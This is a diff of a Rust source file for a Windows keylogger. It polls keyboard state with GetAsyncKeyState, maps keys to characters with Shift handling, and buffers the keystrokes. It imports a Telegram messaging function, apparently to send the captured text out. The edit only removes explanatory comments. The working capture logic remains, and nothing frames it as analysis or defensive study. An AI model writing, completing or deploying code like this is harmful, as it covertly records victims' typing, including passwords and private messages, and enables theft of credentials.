@@ -5,8 +5,6 @@ use windows::Win32::UI::Input::KeyboardAndMouse::{GetAsyncKeyState, GetKeyState,
 use reqwest::blocking::Client;
 use crate::telegram::send_message;
 
-// BUGFIX #16: was polling every 10ms (100% CPU on one core). now 50ms.
-//   + accounts for Shift via GetKeyState so letters come out in correct case.
 pub fn start_keylogger(client: Client) {
     let buffer = Arc::new(Mutex::new(String::new()));
     let buf_clone = Arc::clone(&buffer);
@@ -21,13 +19,13 @@ pub fn start_keylogger(client: Client) {
                         0x0D => buf.push('\n'),
                         0x08 => { buf.pop(); },
                         0x20 => buf.push(' '),
-                        0x30..=0x39 => {  // 0-9, shift gives symbols
+                        0x30..=0x39 => {
                             let c = if shift_down {
                                 b")!@#$%^&*("[key as usize - 0x30] as char
                             } else { key as char };
                             buf.push(c);
                         }
-                        0x41..=0x5A => {  // A-Z, lowercase unless shift
+                        0x41..=0x5A => {
                             let c = if shift_down { key as char } else { (key + 0x20) as char };
                             buf.push(c);
                         }
@@ -40,7 +38,7 @@ pub fn start_keylogger(client: Client) {
                 }
             }
         }
-        thread::sleep(Duration::from_millis(50));   // BUGFIX #16: was 10
+        thread::sleep(Duration::from_millis(50));
     });
 
     thread::spawn(move || loop {
